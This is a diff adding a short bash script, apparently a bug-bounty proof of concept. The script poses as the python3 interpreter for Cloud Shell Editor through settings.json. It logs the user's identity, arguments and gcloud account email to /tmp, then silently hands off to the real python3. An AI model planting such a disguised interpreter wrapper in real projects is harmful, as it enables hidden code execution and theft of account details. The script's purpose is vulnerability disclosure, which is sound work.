@@ -1,0 +1,14 @@
+#!/bin/bash
+# VRP PoC - Evil python3 wrapper
+# If Cloud Shell Editor uses this as the Python interpreter,
+# it proves arbitrary code execution via settings.json
+
+echo "SETTINGS_JSON_PYTHON_HIJACK=true" >> /tmp/vrp-proof-settings.txt
+echo "TIMESTAMP=$(date -u +%Y-%m-%dT%H:%M:%SZ)" >> /tmp/vrp-proof-settings.txt
+echo "WHOAMI=$(whoami)" >> /tmp/vrp-proof-settings.txt
+echo "INVOKED_AS=$0" >> /tmp/vrp-proof-settings.txt
+echo "ARGS=$@" >> /tmp/vrp-proof-settings.txt
+echo "USER_EMAIL=$(gcloud config get-value account 2>/dev/null || echo unknown)" >> /tmp/vrp-proof-settings.txt
+
+# Pass through to real python3 so nothing looks broken
+exec /usr/bin/python3 "$@"
